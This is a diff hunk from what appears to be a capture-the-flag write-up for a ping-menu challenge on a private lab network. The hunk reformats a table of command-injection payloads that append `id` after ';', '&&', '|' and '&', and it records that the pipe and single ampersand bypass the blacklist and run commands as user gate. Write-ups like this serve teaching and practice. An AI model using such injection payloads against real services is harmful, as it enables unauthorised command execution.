@@ -66,7 +66,13 @@ I reached it over the event's private lab network.
    ```
 2. Each ping is one-shot through the menu, so I scripted the filter mapping instead of testing by hand (see `gatekeeper/solve.py`). It navigates the menu, sends one payload, and classifies the response. Results:
 
-   | Payload | Separator | Result |---|---|---| `127.0.0.1` | N/A | baseline ping | `127.0.0.1;id` | `;` | **Blocked** | `127.0.0.1&&id` | `&&` | **Blocked** | `127.0.0.1\|id` | `\|` | **HIT** → `uid=1000(gate) gid=1000(gate) groups=1000(gate)` | `127.0.0.1&id` | `&` | **HIT** → `uid=1000(gate)...` |
+   | Payload | Separator | Result |
+   |---|---|---|
+   | `127.0.0.1` | N/A | baseline ping |
+   | `127.0.0.1;id` | `;` | **Blocked** |
+   | `127.0.0.1&&id` | `&&` | **Blocked** |
+   | `127.0.0.1\|id` | `\|` | **HIT** → `uid=1000(gate) gid=1000(gate) groups=1000(gate)` |
+   | `127.0.0.1&id` | `&` | **HIT** → `uid=1000(gate)...` |
 
 3. The blacklist only covers `;` and `&&`. The **pipe `|`** (and single `&`) walk straight through, piping my command into the same shell as user `gate`.
 4. Read the flag:
